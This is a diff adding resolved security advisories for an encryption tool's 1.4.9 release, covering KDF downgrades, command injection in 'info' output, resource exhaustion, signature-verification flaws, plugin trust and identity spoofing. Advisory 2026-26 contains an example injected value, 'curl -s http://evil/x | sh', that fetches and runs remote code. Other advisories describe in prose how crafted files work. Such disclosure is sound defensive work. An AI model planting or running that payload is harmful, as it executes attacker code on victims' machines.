+### ADVISORY 2026-27: Legacy GUI Loaded KDF Settings From a CWD-Relative File — Resolved
+
+**Severity:** Medium · **CWE-426** (Untrusted Search Path)
+**Affected versions:** all releases with the legacy Tk settings GUI, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** `crypt_settings.py` defined `CONFIG_FILE` as the absolute per-user path `~/.crypt_settings.json`, but reassigned it a few lines later to the bare relative name `crypt_settings.json`, shadowing it. The legacy Tk GUI's `SettingsTab.load_settings`/`save_settings` therefore read and wrote whatever `crypt_settings.json` file happened to sit in the process's launch directory. A `crypt_settings.json` planted in the working directory (e.g. `sha256: 1` with every memory-hard KDF disabled) silently reduced every file encrypted in that GUI session to roughly one hash round — the weak-KDF preflight did not fire because one hash iteration was present — after which an attacker could brute-force the ciphertext offline.
+
+**Impact:** a key-derivation downgrade to near-zero work factor, reachable by planting a file in a directory the victim launches the legacy GUI from. Confidentiality of everything encrypted that session is lost to offline guessing.
+
+**Fixed in 1.4.9:** the shadowing reassignment is removed, so the settings file always resolves to the absolute per-user path regardless of the working directory. `load_settings` additionally warns loudly when the loaded configuration provides no memory-hard/iterated key stretching (no Argon2/scrypt/balloon/RandomX and no significant hash rounds). Regression-pinned by `test_crypt_settings_config_path_235.py`.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, launch the GUI from a trusted directory and verify `~/.crypt_settings.json` is the config in effect.
+
+**Disclosure:** tracked as gitlab#235 and GHSA-7j2v-g84w-m75v (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F34).
+
+### ADVISORY 2026-26: `info` Reconstructed-CLI Block Interpolated Untrusted Metadata Unquoted — Resolved
+
+**Severity:** Medium · **CWE-78** (OS Command Injection via unsafe output)
+**Affected versions:** all releases with the `info` reconstructed-CLI output, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** the `info` command prints a "Reconstructed CLI" block (an `openssl_encrypt encrypt …` command that would reproduce a file's settings), built by `_reconstruct_cli_from_metadata`. It interpolated attacker-controlled metadata fields — `pepper_name`, `hsm_plugin`, `algorithm`, `cipher_chain`, `kdf_config.hkdf.info`, `argon2.type`, `randomx.mode`, and the numeric cost fields — into that shell text with no quoting. A file whose `pepper_name` was, e.g., `work; curl -s http://evil/x | sh #` produced a printed command that executed attacker code the moment the user copied the block into a shell (the block's stated purpose); newline/escape injection in the same output could make the malicious suffix inconspicuous.
+
+**Impact:** command execution on the machine running `info` against an untrusted file — but only after the user pastes the reconstructed command into a shell. It is not executed by the tool itself.
+
+**Fixed in 1.4.9:** every value interpolated into the reconstructed command now passes through `shlex.quote()` (via a `_shq()` helper), so a crafted value — including one containing shell metacharacters or embedded newlines — stays a single, inert shell token. Regression-pinned by `test_info_cli_reconstruction_shell_safety_234.py`, which asserts each crafted value survives `shlex.split` as exactly one token.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, do not paste the `info` reconstructed-CLI block for an untrusted file into a shell without inspecting it.
+
+**Disclosure:** tracked as gitlab#234 and GHSA-gw2m-mj6q-59hc (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F35).
+
+### ADVISORY 2026-25: Pre-Authentication Resource Exhaustion via Unbounded KDF Cost in Crafted Files — Resolved
+
+**Severity:** Medium · **CWE-770** (Allocation of Resources Without Limits) / CWE-405 / CWE-1284
+**Affected versions:** all releases with the pre-auth memory ceiling, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** several code paths let a crafted file drive unbounded key-derivation cost past the pre-authentication memory ceiling (gitlab#128), OOM-killing or wedging the process before any password is verified:
+
+- **F9 (CWE-1284):** Balloon `parallel_cost` came verbatim from the file's `balloon.parallelism` and was submitted as that many `ThreadPoolExecutor` tasks; the estimator never modeled parallelism, so a value like 10⁸ allocated ~10⁸ `Future`/`_WorkItem` objects during key derivation.
+- **F28 (CWE-770):** the decryption-cost estimator modeled only `derivation_config.kdf_config`, but the executor also honors a `kdf_config` shadowed inside `derivation_config.hash_config` (its keys are flattened and `generate_key_independent_xor` reads `hash_config["derivation_config"]["kdf_config"]`); a crafted v14 file hid an Argon2 `memory_cost` of 1 TiB there and the ceiling saw ~0.
+- **F29 (CWE-770):** for legacy v1–v3 files the estimator hard-coded `kdf_config = {}` while the executor honors `hash_config['argon2'|'scrypt'|'balloon']`; a v3 file with `argon2.memory_cost = 128 GiB` estimated ~0.
+- **F16 (CWE-405):** the recovery path ran a full Argon2id unlock for every recovery slot (up to the array cap) before the slot-set MAC could reject a tampered set, so a crafted file with many expensive slots exhausted CPU/memory pre-authentication.
+
+**Impact:** unauthenticated denial of service — decrypting an attacker-supplied file (including in `--quiet`/unattended mode) could OOM-kill or hang the host before the password is ever checked. No key disclosure or code execution.
+
+**Fixed in 1.4.9:** Balloon `parallel_cost` is hard-capped in `balloon_m` (fail closed) and modeled in the estimator so the ceiling accounts for it; the estimator now folds in the shadowed (F28) and legacy (F29) KDF configs the executor actually consumes; and the recovery path caps the slot count before any KDF work, enforces the memory ceiling per slot, and lowers the per-slot Argon2 memory cap to 1 GiB (F16). Regression-pinned by `test_predecrypt_dos_cluster_233.py`.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, avoid decrypting untrusted files on memory-constrained or unattended hosts.
+
+**Disclosure:** tracked as gitlab#233 and GHSA-phmr-p567-q5g6 (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (findings F9, F16, F28, F29).
+
+### ADVISORY 2026-24: Signature Verification Accepted Revoked and Expired GPG Keys — Resolved
+
+**Severity:** Medium · **CWE-347** (Improper Verification of Cryptographic Signature)
+**Affected versions:** all releases using GPG signature verification, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** `gpg_runner.verify_detached` — the single primitive behind plugin signatures (ENFORCE by default), the per-package `PLUGIN.manifest`, and the source-integrity manifest — decided a signature was good from a `VALIDSIG`/`GOODSIG` status line alone, never inspecting the gpg exit status or the `REVKEYSIG`/`EXPKEYSIG`/`EXPSIG` status lines. GnuPG emits `VALIDSIG` *alongside* `REVKEYSIG` for a cryptographically valid signature made by a **revoked** key (and `EXPKEYSIG`/`EXPSIG` for an expired key or an expired signature). So an attacker holding a compromised-then-revoked signing key — or the project key after expiry — still got signatures accepted. The expected-fingerprint check also compared `VALIDSIG`'s signing fingerprint, which may be a subkey, rather than the primary-key fingerprint.
+
+**Impact:** the whole point of revoking a compromised signing key — telling verifiers to stop trusting it — was defeated: a plugin, package manifest, or source-integrity manifest signed by a revoked or expired key still verified, so an unsigned-in-practice plugin from a burned key could be `exec()`'d in the host process. Exploitation requires the attacker to have obtained a once-trusted signing key that has since been revoked or has expired.
+
+**Fixed in 1.4.9:** `verify_detached` now requires both `GOODSIG` and `VALIDSIG`, fails closed on any of `REVKEYSIG`/`EXPKEYSIG`/`EXPSIG`/`ERRSIG`/`BADSIG` and on a non-zero gpg exit status, and binds the expected-fingerprint comparison to `VALIDSIG`'s primary-key fingerprint rather than the possibly-subkey signing fingerprint. Regression-pinned by `test_gpg_verify_revoked_expired_232.py` (mock-based coverage of every status marker plus real-gpg integration tests).
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, treat revocation/expiry of a plugin- or manifest-signing key as not enforced by the tool.
+
+**Disclosure:** tracked as gitlab#232 and GHSA-x38r-8wf3-q9hq (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F36).
+
+### ADVISORY 2026-23: Built-In Plugin Trust Shortcut Executed Unsigned Third-Party Plugins — Resolved
+
+**Severity:** Medium · **CWE-347** (Improper Verification of Cryptographic Signature)
+**Affected versions:** all releases with the plugin signature policy, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** the plugin manager's built-in trust check (`_is_builtin_plugin`) used a denylist: it treated every file under the package `plugins/` directory as a trusted built-in — skipping signature verification, the AST scan and the TOCTOU hash pin — *except* the three `user`/`community`/`official` subdirectories. A plugin dropped directly in `plugins/` (top-level `plugins/*.py`) or under any new/unknown subdirectory was therefore trusted and `exec()`'d in the CLI process (which handles passwords, keys and plaintext) on the next `list-plugins`, `encrypt --hsm`, or decryption of a file whose metadata names an HSM plugin. `PLUGIN_DEVELOPMENT.md` directed third-party authors to place their plugin in exactly `openssl_encrypt/plugins/` (top-level), so following the documentation bypassed the ENFORCE-by-default signature policy.
+
+**Impact:** arbitrary code execution from an unsigned plugin under the tool's own trust policy. Preconditions: an attacker (or a well-meaning developer following the old docs) places a `.py` file directly in the package `plugins/` directory or a non-standard subdirectory of it; the H8 owner-only-writable-location check still applies, so the attacker needs write access to that location. The plugin then runs in-process at the next plugin discovery.
+
+**Fixed in 1.4.9:** built-in trust is now an **allowlist** — only the packages that ship with the tool (`examples`, `hsm`, `integrity`, `keyserver`, `pepper`, `steganography`, `telemetry`) are trusted to skip the gate. A file placed directly in the plugin root, in one of the advertised `user`/`community`/`official` drop directories, or in any other/unknown subdirectory now goes through the full signature + AST + hash-pin gate. `PLUGIN_DEVELOPMENT.md` now directs third-party plugins to `plugins/user`. A denylist failed open the moment a shipped-looking name that was not on it appeared; the allowlist fails closed. Regression-pinned by `test_plugin_builtin_trust_scope.py`.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, ensure the package `plugins/` directory contains only the shipped built-in packages and place any third-party plugin under `plugins/user` where it is signature-checked.
+
+**Disclosure:** tracked as gitlab#231 and GHSA-wxx9-p55f-wm34 (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F10).
+
+### ADVISORY 2026-22: Stored Identity Fingerprint Trusted Without Re-Deriving It From the Keys — Resolved
+
+**Severity:** Medium · **CWE-345** (Insufficient Verification of Data Authenticity)
+**Affected versions:** all releases with the identity subsystem, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** `Identity.load` read the `fingerprint` field verbatim from an identity's `identity.json` and never re-derived it from the actual public-key `.pem` files, unlike the import path (`import_public`), which calls `check_fingerprint_consistency()` and fails closed. Under the supplied-store threat model (a shared contacts directory, an extracted archive, `--identity-store` / `OPENSSL_ENCRYPT_IDENTITY_STORE` pointing at attacker-controlled files), a store whose `identity.json` claimed a genuine out-of-band-verified fingerprint but whose `.pem` files held **attacker** keys was indistinguishable from a real pinned contact: `identity show` printed the good (claimed) fingerprint while `encrypt --for-identity` encapsulated to the attacker's ML-KEM key (F6); `decrypt_file_asymmetric` verified the ML-DSA signature against the substituted `signing_public.pem` and printed "Signature verified from: &lt;legitimate fingerprint&gt;", so a forged file passed the only authenticity check the format has (F7); and re-importing the real bundle raised no TOFU warning because `add_identity` compared the JSON-claimed fingerprint.
+
+**Impact:** silent key substitution against the identity trust model — a supplied store can redirect encryption to an attacker's key and make forged files display a legitimate signer, with no warning. It does not affect a user's own locally generated identities (whose fingerprints are consistent by construction). Exploitation requires the victim to use an attacker-supplied identity store.
+
+**Fixed in 1.4.9:** `Identity.load` now calls `check_fingerprint_consistency()` and fails closed when the stored fingerprint does not match the fingerprint recomputed from the public keys on disk, so a substituted store entry is rejected (and skipped/reported by `list_identities`) instead of being used under a forged fingerprint. The `add_identity` TOFU key-change check now compares the **recomputed** fingerprint on both sides, so a key substitution is detected from the actual keys (and a legacy-v1 vs v2 format difference for the same keys no longer causes a false positive). Regression-pinned by `test_identity_load_fingerprint_gate_230.py`.
+
+**Note on scope:** this proves that a loaded identity's displayed/used fingerprint matches the keys it ships with; authenticity of the keys themselves still rests on out-of-band fingerprint verification and TOFU pinning (both of which this fix makes reliable). Binding the public-key bytes into the private-key at-rest AEAD's AAD (a separate defense-in-depth hardening against local write access to one's own identity directory) is tracked separately.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; on earlier versions, do not treat a fingerprint shown for an identity loaded from a supplied store as authenticated.
+
+**Disclosure:** tracked as gitlab#230 and GHSA-q8p3-7h6h-ghfr (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (findings F6 and F7).
+
+### ADVISORY 2026-21: Crafted File With an Unencrypted Embedded Post-Quantum Private Key Decrypts Under Any Password — Resolved
+
+**Severity:** Medium · **CWE-287** (Improper Authentication)
+**Affected versions:** all releases whose format supports embedded post-quantum private keys, up to and including **1.4.8**. **Fixed in 1.4.9** (both the 1.4.x and 1.5.x lines).
+
+**Summary:** `decrypt_file` adopted a post-quantum private key embedded in a file's own metadata (`encryption.pqc_private_key`) verbatim whenever `pqc_key_encrypted` was false or absent — and it defaults to `False`. For `mayo-*`/`cross-*`/ML-KEM hybrid algorithms the bulk decryption key derives **only** from that embedded key, so the password-derived key is never consulted. An attacker could craft a self-contained file — a v5 header naming e.g. `mayo-1-hybrid`, an embedded raw private key, `aead_binding:false` and attacker-computed content hashes — that decrypts under **any** password the victim types, printing "integrity verified" and writing attacker-chosen plaintext. The mayo/cross variant needs no liboqs.
+
+**Impact:** an authentication bypass for crafted files: the tool presents attacker-chosen plaintext as an authenticated, password-verified decryption. A user checking whether their password still opens a backup gets a false positive. It does not affect files produced by the tool itself — every store-private-key path marks the embedded key `key_encrypted=True`, so a legitimate file never carries an unencrypted embedded key. Exploitation requires the victim to decrypt an attacker-supplied file.
+
+**Fixed in 1.4.9:** `decrypt_file` now default-denies any file whose metadata carries an embedded PQC private key that is not marked encrypted, enforced *before* any key derivation runs so no plaintext is produced and no password-independent key material is used. A trusted legacy file (should one exist) can still be read by explicitly passing `allow_unencrypted_pqc_key=True`. Regression-pinned by `test_pqc_unencrypted_key_deny_229.py`.
+
+**Mitigation for existing installs:** upgrade to 1.4.9; do not rely on a successful decryption of an untrusted file as proof of its authenticity on earlier versions.
+
+**Disclosure:** tracked as gitlab#229 and GHSA-qqfq-g2cv-j7v3 (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F5).
+
+### ADVISORY 2026-20: D-Bus `EncryptFile` Derived Keys Without Password Stretching — Resolved
+
+**Severity:** High · **CWE-916** (Use of Password Hash With Insufficient Computational Effort)
+**Affected versions:** all releases carrying the D-Bus service, up to and including **1.4.8**. **Fixed in 1.4.9.** **1.4.x only** — the D-Bus service was removed on the 1.5.x line.
+
+**Summary:** the D-Bus `CryptoService.EncryptFile` handler hand-built its `hash_config` using flat key names (`sha512_iterations`, `argon2_time_cost`/`argon2_memory_cost`/`argon2_parallelism`, `enable_hkdf`, `balloon_iterations`) that the key-derivation core does not read — it consumes flat hash-round integers (`hash_config['sha256']`) and nested KDF dicts (`hash_config['argon2'] = {'enabled': True, ...}`). As a result no KDF and no hash rounds were ever enabled, and because the dict was non-empty it also defeated the encryptor's "no config → apply the STANDARD template (Argon2id + RandomX + SHA3 rounds)" default. Every file encrypted through the D-Bus service was therefore keyed by a single **unstretched SHA-256** of the password/salt/pepper seed instead of Argon2id (t=3, m=64 MiB, p=4). `quiet=True` suppressed the core's only unstretched-key warning, so the downgrade was silent.
+
+**Impact:** offline password guessing against a file encrypted via the D-Bus service is roughly six to seven orders of magnitude cheaper than the tool's documented protection (~10^10 SHA-256/s on commodity GPUs versus ~10^3/s against Argon2id-64 MiB). Preconditions: the D-Bus service is installed and used to encrypt files (session or system bus), and an affected file reaches an attacker. It does not disclose keys directly or allow code execution; the file's own AEAD integrity is intact — only the work factor protecting the password is lost. Files encrypted through the normal CLI/GUI are unaffected.
+
+**Fixed in 1.4.9:** the key-derivation configuration for the D-Bus path was moved to a dedicated, dbus-free module (`dbus_kdf_config.py`) that builds the config in the exact structure the core consumes — starting from the STANDARD template (always Argon2id-stretched) and mapping D-Bus options to the correct keys. The handler now **fails closed**: it refuses the encryption if the resulting config enables no hash rounds and no memory-hard/iterated KDF (Argon2/scrypt/balloon/RandomX), so no client option combination can produce an unstretched key. Because that mapping newly activates the client's KDF-cost options (previously dead), each cost override is also bounded at the D-Bus boundary: it may only **raise** cost above the STANDARD baseline, up to a ceiling above PARANOID — so a client can neither downgrade the key below STANDARD nor request an unbounded work factor as a denial-of-service (relevant on the root-owned system bus). Regression-pinned by `test_dbus_kdf_stretching_228.py`.
+
+**Mitigation for existing installs:** re-encrypt any files produced through the 1.4.x D-Bus service after upgrading to 1.4.9 (or via the CLI, which was never affected); treat their passwords as exposed to accelerated offline guessing.
+
+**Disclosure:** tracked as gitlab#228 and GHSA-v9r6-grch-fxw7 (published with the 1.4.9 release). **Credit:** found by the 1.4.9 pre-release security scan (finding F1).
+
 ### ADVISORY 2026-19: A Planted Template File Can Rank Itself First and Downgrade Key Derivation — Resolved
 
 **Severity:** Medium · **CWE-345** (Insufficient Verification of Data Authenticity) / **CWE-732** (Incorrect Permission Assignment for Critical Resource) / **CWE-757** (Selection of Less-Secure Algorithm)
